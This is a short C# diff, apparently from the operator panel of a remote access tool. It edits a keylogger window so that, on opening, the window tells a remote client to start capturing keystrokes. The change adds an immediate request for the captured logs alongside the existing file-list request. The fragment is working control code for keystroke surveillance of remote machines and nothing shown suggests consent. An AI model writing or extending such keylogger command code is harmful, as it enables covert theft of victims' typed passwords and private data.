@@ -42,12 +42,13 @@ public partial class KeyloggerWindow : ThemedWindow
             Lang.LanguageChanged -= ApplyLanguage;
         };
 
-        // Auto-start capturing on open + load file list (staggered to avoid burst when many windows open)
+        // Auto-start capturing on open + immediately fetch live buffer + file list
         Loaded += async (_, _) =>
         {
             await Task.Delay(Random.Shared.Next(0, 250));
             await _server.SendToClient(_clientId, new Packet { Type = PacketType.KeyloggerStart });
             _capturing = true; UpdateBadge(); _autoRefresh.Start();
+            await _server.SendToClient(_clientId, new Packet { Type = PacketType.KeyloggerGetLogs });
             await _server.SendToClient(_clientId, new Packet { Type = PacketType.KeyloggerListFiles });
             ServerWindow.ReportGlobalActivity("Keylogger started", _clientId, "complete");
             ServerWindow.LogGlobal($"[KEYLOG] Keylogger started for client {_clientId}.");
